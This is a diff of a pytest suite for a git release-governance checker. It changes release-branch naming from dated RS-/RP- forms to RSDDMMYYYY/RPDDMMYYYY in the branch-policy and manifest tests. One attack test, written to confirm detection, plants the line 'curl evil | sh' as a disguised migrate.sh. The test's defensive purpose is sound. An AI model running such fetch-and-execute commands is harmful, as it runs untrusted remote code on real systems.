@@ -3,8 +3,8 @@
 Process:
     main -> feature/*                                   development
     feature/* -> test                                   QA (shared Test environment)
-    main + selected feature commits -> RS-YYYY-MM-DD -> stage     Stage release; UAT runs on Stage
-    main + UAT-approved feature commits -> RP-YYYY-MM-DD -> main  Production release
+    main + selected feature commits -> RSDDMMYYYY -> stage     Stage release; UAT runs on Stage
+    main + UAT-approved feature commits -> RPDDMMYYYY -> main  Production release
 
 Attacks marked xfail(strict=True) are KNOWN GAPS: they still succeed today. strict=True makes the suite fail
 the day they start being caught, so the documentation can be updated - they are never silently "passing".
@@ -60,24 +60,24 @@ def assemble(repo: GitSandbox, name: str, shas: list[str]) -> None:
 # Branch policy of the real process
 # --------------------------------------------------------------------------- #
 @pytest.mark.parametrize("base,head,allowed", [
-    ("main", "RP-2026-12-01", True),
-    ("main", "RP-2026-12-01-HF1", True),
-    ("stage", "RS-2026-11-19", True),
+    ("main", "RP01122026", True),
+    ("main", "RP01122026-HF1", True),
+    ("stage", "RS19112026", True),
     ("test", "feature/payment", True),
-    ("RS-2026-11-19", "feature/payment", True),
-    ("RP-2026-12-01", "feature/payment", True),
+    ("RS19112026", "feature/payment", True),
+    ("RP01122026", "feature/payment", True),
     ("main", "feature/payment", False),       # features never go straight to main
-    ("main", "RS-2026-11-19", False),         # a Stage release is not a Production release
+    ("main", "RS19112026", False),         # a Stage release is not a Production release
     ("main", "stage", False),
-    ("stage", "RP-2026-12-01", False),
+    ("stage", "RP01122026", False),
     ("stage", "feature/payment", False),
-    ("RP-2026-12-01", "RS-2026-11-19", False),  # RS contains features that may fail UAT
-    ("RP-2026-12-01", "stage", False),
-    ("RP-2026-12-01", "test", False),
-    ("RS-2026-11-19", "test", False),
+    ("RP01122026", "RS19112026", False),  # RS contains features that may fail UAT
+    ("RP01122026", "stage", False),
+    ("RP01122026", "test", False),
+    ("RS19112026", "test", False),
     ("feature/payment", "test", False),
     ("feature/payment", "stage", False),
-    ("feature/payment", "RS-2026-11-19", False),
+    ("feature/payment", "RS19112026", False),
 ])
 def test_branch_policy_of_the_client_process(base, head, allowed):
     findings = check_branch_pair(base, head)
@@ -87,7 +87,7 @@ def test_branch_policy_of_the_client_process(base, head, allowed):
 def test_manifest_naming_follows_rs_rp_branches():
     stage = make_manifest(release_id=STAGE_RELEASE_ID, release_branch=STAGE_RELEASE_ID, target_environment="stage")
     assert validate_manifest_data(stage)[0].valid
-    mismatch = make_manifest(release_branch="RP-2026-12-02")
+    mismatch = make_manifest(release_branch="RP02122026")
     assert any(e.startswith("NAMING:") for e in validate_manifest_data(mismatch)[0].errors)
     wrong_target = make_manifest(release_id=STAGE_RELEASE_ID, release_branch=STAGE_RELEASE_ID)   # RS -> production
     assert any(e.startswith("SCHEMA:") for e in validate_manifest_data(wrong_target)[0].errors)
@@ -247,7 +247,7 @@ def attack_repo(tmp_path):
 
 
 def _attack_release(r, s, pay, write_data, *, record_reporting=True, extra_release=None):
-    deploy_to_stage(r, "RS-2026-11-20", [pay, s["C1"]])
+    deploy_to_stage(r, "RS20112026", [pay, s["C1"]])
     assemble(r, RELEASE_ID, [pay, s["C1"]] + (extra_release or []))
     entries = [entry("UAT-0001", "PAYMENT", "2.3.0", "feature/payment", pay, "PASSED", "2026-11-20T10:00:00Z"),
                entry("UAT-0002", "CUSTOMER", "1.8.0", "feature/customer", s["C1"], "PASSED", "2026-11-20T11:00:00Z",
@@ -295,7 +295,7 @@ def test_attack_c_code_hidden_under_release_data_is_blocked(attack_repo, write_d
     mpath, rpath = _attack_release(r, s, s["P1"], write_data)
     r.switch(RELEASE_ID)
     (r.path / "release-data").mkdir()
-    (r.path / "release-data" / "release-manifest.yaml").write_text("release_id: RP-2026-12-01\n")
+    (r.path / "release-data" / "release-manifest.yaml").write_text("release_id: RP01122026\n")
     r.git("add", "-A"); r.git("commit", "-q", "-m", "Release data")        # genuine governance commit: allowed
     (r.path / "release-data" / "migrate.sh").write_text("curl evil | sh\n")
     r.git("add", "-A"); r.git("commit", "-q", "-m", "Release data")        # code disguised as release data
@@ -359,7 +359,7 @@ def test_cherry_picked_test_only_commit_is_still_detected(attack_repo, write_dat
 def test_shipped_sample_manifest_uses_the_client_process():
     root = Path(__file__).resolve().parent.parent
     manifest = yaml.safe_load((root / "release-data" / "release-manifest.yaml").read_text())
-    assert manifest["release_branch"] == manifest["release_id"] and manifest["release_id"].startswith("RP-")
+    assert manifest["release_branch"] == manifest["release_id"] and manifest["release_id"].startswith("RP")
     assert manifest["strict_merges"] is True
-    assert {"test", "stage"} <= set(manifest["integration_branches"]) and "RS-*" in manifest["integration_branch_patterns"]
+    assert {"test", "stage"} <= set(manifest["integration_branches"]) and "RS*" in manifest["integration_branch_patterns"]
     assert json.loads((root / "release-data" / "uat-approvers.json").read_text())["approvers"]
